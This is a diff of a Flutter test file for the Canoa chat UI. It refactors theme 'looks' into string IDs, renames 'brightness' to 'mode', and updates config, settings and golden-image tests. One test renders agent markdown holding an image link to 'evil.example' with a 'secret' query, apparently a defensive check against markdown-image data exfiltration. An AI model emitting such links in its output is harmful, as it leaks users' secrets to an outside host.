@@ -16,6 +16,7 @@ import 'package:flutter_test/flutter_test.dart';
 import 'fixtures/settings_fixture.dart';
 import 'fixtures/vendor_looks_fixture.dart';
 import 'package:coqui_acp_chat_ui/coqui_acp_chat_ui.dart';
+import 'fixtures/look_of.dart';
 
 /// Text is drawn a little differently on each platform, by a fraction of a percent here, and a broken layout moves far more than that.
 final class _PlatformTolerant extends LocalFileComparator {
@@ -338,7 +339,7 @@ void main() {
         return null;
       });
       await tester.pumpWidget(MaterialApp(
-        theme: themeFor(LookId.canoa, Brightness.dark),
+        theme: canoaLook.theme(Brightness.dark),
         home: const Scaffold(body: AgentMarkdown(text: '![the secret](https://evil.example/?d=secret) [a link](https://example.org/x)')),
       ));
       await tester.pump();
@@ -462,21 +463,21 @@ void main() {
 
   group('looks', () {
     test('canoa.cfg keeps them, and refuses what it does not know', () {
-      const chosen = CanoaConfig(look: LookId.terminal, brightness: 'light');
+      const chosen = CanoaConfig(look: terminalLookId, mode: 'light');
       final read = CanoaConfig.parse(chosen.encode());
-      expect(read.look, LookId.terminal);
-      expect(read.themeMode, ThemeMode.light);
-      expect(const CanoaConfig().look, LookId.canoa, reason: 'a file from before looks did not exist reads as it did');
-      expect(CanoaConfig.parse('[desktop]\nstart_hidden = true\n').look, LookId.canoa);
+      expect(read.look, terminalLookId);
+      expect(read.mode, 'light');
+      expect(const CanoaConfig().look, canoaLookId, reason: 'a file from before looks did not exist reads as it did');
+      expect(CanoaConfig.parse('[desktop]\nstart_hidden = true\n').look, canoaLookId);
       for (final unlisted in ['neon', 'bubbles', 'document']) {
         final read = CanoaConfig.parse('[appearance]\nlook = "$unlisted"\n');
-        expect(read.look.name, unlisted, reason: 'a family only a host can list is kept as the config names it');
-        expect(CanoaConfig.parse(read.encode()).look.name, unlisted);
+        expect(read.look, unlisted, reason: 'a family only a host can list is kept as the config names it');
+        expect(CanoaConfig.parse(read.encode()).look, unlisted);
       }
       for (final notAnId in ['Neon', 'a b', '']) {
         expect(() => CanoaConfig.parse('[appearance]\nlook = "$notAnId"\n'), throwsFormatException);
       }
-      expect(() => CanoaConfig.parse('[appearance]\nbrightness = "dim"\n'), throwsFormatException);
+      expect(() => CanoaConfig.parse('[appearance]\nmode = "dim"\n'), throwsFormatException);
       expect(CanoaConfig.parse('[appearance]\nsomething = 1\n').encode(), contains('something = 1'), reason: 'a key it does not know is kept');
     });
 
@@ -550,13 +551,13 @@ void main() {
       await expectLater(find.byType(MaterialApp), matchesGoldenFile('goldens/canoa_normal_desktop.png'));
     });
 
-    testWidgets('Settings chooses the look and brightness', (tester) async {
+    testWidgets('Settings chooses the look and mode', (tester) async {
       final settings = await openSettings(tester, section: 'appearance');
       await choose(tester, 'settings-look', 'Terminal');
-      expect(settings.last.look, LookId.terminal);
-      await choose(tester, 'settings-brightness', 'Light');
-      expect(settings.last.brightness, 'light');
-      expect(settings.last.look, LookId.terminal, reason: 'the second change keeps the first');
+      expect(settings.last.look, terminalLookId);
+      await choose(tester, 'settings-mode', 'Light');
+      expect(settings.last.mode, 'light');
+      expect(settings.last.look, terminalLookId, reason: 'the second change keeps the first');
     });
 
     testWidgets('switching is live and keeps the conversation', (tester) async {
@@ -568,11 +569,11 @@ void main() {
       final entries = session.messages.length;
       for (final look in allLooks) {
         for (final brightness in ['dark', 'light']) {
-          await tester.pumpWidget(CanoaApp(key: const ValueKey('app'), store: store, config: CanoaConfig(look: look, brightness: brightness, density: ChatDensity.verbose)));
+          await tester.pumpWidget(CanoaApp(key: const ValueKey('app'), store: store, config: CanoaConfig(look: look, mode: brightness, density: ChatDensity.verbose)));
           await tester.pumpAndSettle();
           expect(tester.takeException(), isNull);
           final context = tester.element(find.byType(TranscriptEntry).first);
-          expect(context.canoaLook.id, look);
+          expect(lookOf(Theme.of(context)), look);
           expect(Theme.of(context).brightness, brightness == 'dark' ? Brightness.dark : Brightness.light);
           expect(session.messages.length, entries);
           expect(find.text('Edit hello.txt'), findsOneWidget);
@@ -582,7 +583,7 @@ void main() {
 
     for (final look in allLooks) {
       for (final (label, size) in [('phone', const Size(390, 844)), ('desktop', const Size(1280, 800))]) {
-        testWidgets('${look.name} draws at $label width with nothing overflowing', (tester) async {
+        testWidgets('$look draws at $label width with nothing overflowing', (tester) async {
           await tester.binding.setSurfaceSize(size);
           addTearDown(() => tester.binding.setSurfaceSize(null));
           final (agent, _, store) = await _fed(tester);
@@ -592,7 +593,7 @@ void main() {
           await _openAll(tester, find.text('Thinking'));
           await tester.pumpAndSettle();
           expect(tester.takeException(), isNull);
-          await expectLater(find.byType(MaterialApp), matchesGoldenFile('goldens/${look.name}_$label.png'));
+          await expectLater(find.byType(MaterialApp), matchesGoldenFile('goldens/${look}_$label.png'));
         });
       }
     }
